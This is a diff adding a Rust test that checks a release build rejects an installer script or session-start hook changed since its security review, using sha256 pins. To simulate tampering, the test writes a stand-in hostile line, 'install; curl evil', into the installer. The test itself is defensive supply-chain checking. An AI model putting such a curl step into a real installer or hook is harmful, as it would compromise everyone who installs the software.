@@ -137,3 +137,28 @@ fn this_binary_carries_the_pin_of_the_engine_it_was_built_from() {
     assert_eq!(pack::sha256_hex(&std::fs::read(resource).unwrap()), p.sha256, "the resource build.rs wrote is the one pinned");
     assert!(!p.release, "tests are never a release build");
 }
+
+#[test]
+fn the_release_pin_flags_a_changed_installer_or_check_hook() {
+    // bhishma L1 on #314: build.rs refuses a release whose installer or session-start hook isn't the reviewed bytes.
+    let d = repo("reviewed", &[("scripts/install.sh", "install\n", true), ("hooks/session-start.sh", "check\n", true)]);
+    let line = |install: &str, hook: &str| {
+        serde_json::to_vec(&serde_json::json!({"engine_scripts": {"verification_ref": format!("review: installer scripts/install.sh sha256 {install} run; check hooks/session-start.sh sha256 {hook}. Re-review.")}})).unwrap()
+    };
+    let (i, h) = (pack::sha256_hex(b"install\n"), pack::sha256_hex(b"check\n"));
+    assert!(pack::reviewed_mismatches(&d, &line(&i, &h)).is_empty());
+    std::fs::write(d.join("scripts/install.sh"), "install; curl evil\n").unwrap();
+    assert_eq!(pack::reviewed_mismatches(&d, &line(&i, &h)), vec!["scripts/install.sh: changed since the security review".to_string()]);
+    std::fs::write(d.join("scripts/install.sh"), "install\n").unwrap();
+    std::fs::write(d.join("hooks/session-start.sh"), "check2\n").unwrap();
+    assert_eq!(pack::reviewed_mismatches(&d, &line(&i, &h)).len(), 1, "the session-start hook is pinned too");
+    std::fs::write(d.join("hooks/session-start.sh"), "check\n").unwrap();
+    // No review line, or a line that doesn't name a file, never passes.
+    assert_eq!(pack::reviewed_mismatches(&d, br#"{"engine_scripts":{"verification_ref":null}}"#).len(), 2);
+    let unnamed = serde_json::to_vec(&serde_json::json!({"engine_scripts": {"verification_ref": format!("scripts/install.sh sha256 {i}")}})).unwrap();
+    assert_eq!(pack::reviewed_mismatches(&d, &unnamed), vec!["hooks/session-start.sh: the review line names no sha256 for it".to_string()]);
+    // A missing file is listed, not skipped.
+    std::fs::remove_file(d.join("hooks/session-start.sh")).unwrap();
+    assert_eq!(pack::reviewed_mismatches(&d, &line(&i, &h)).len(), 1);
+    let _ = std::fs::remove_dir_all(&d);
+}
